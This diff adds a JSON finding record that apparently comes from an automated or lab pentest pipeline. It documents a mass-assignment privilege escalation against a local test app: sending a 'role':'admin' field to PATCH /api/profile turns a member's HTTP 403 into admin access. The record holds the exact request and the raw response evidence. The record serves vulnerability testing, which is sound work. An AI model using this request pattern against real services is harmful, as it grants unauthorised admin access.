@@ -1,0 +1,17 @@
+{
+  "id": "owasp-005-finding",
+  "title": "Mass Assignment -> Privilege Escalation",
+  "vuln_class": "other",
+  "target": "http://127.0.0.1:4005",
+  "component": "PATCH /api/profile ; GET /api/admin/stats",
+  "severity": "medium",
+  "verdict": "confirmed",
+  "poc": {
+    "reproduction_vector": "PATCH http://127.0.0.1:4005/api/profile with header \"Authorization: Bearer tok_mallory\" and JSON body {\"display_name\": \"Mallory\", \"role\": \"admin\"}, then GET http://127.0.0.1:4005/api/admin/stats with the same token",
+    "observed_side_effect": "PRIV-ESC CONFIRMED: member self-promoted to admin via mass assignment.",
+    "tool": "single-target PoC via GuardedRunner",
+    "raw_evidence": "-- Before: Mallory hits the admin endpoint (should be denied):\n{\"error\":\"admins only\"} [HTTP 403]\n-- Attack: PATCH profile with an extra role field:\n{\"message\":\"profile updated\",\"user\":{\"id\":1,\"email\":\"mallory@acme.test\",\"role\":\"admin\",\"display_name\":\"Mallory\"}}\n-- After: Mallory hits the admin endpoint again:\n   {\"secret\":\"ADMIN DASHBOARD: 1,284 tenants, $9.3M MRR\"} [HTTP 200]\n>>> PRIV-ESC CONFIRMED: member self-promoted to admin via mass assignment."
+  },
+  "judge_reasoning": null,
+  "created_at": "2026-11-24T00:00:00Z"
+}
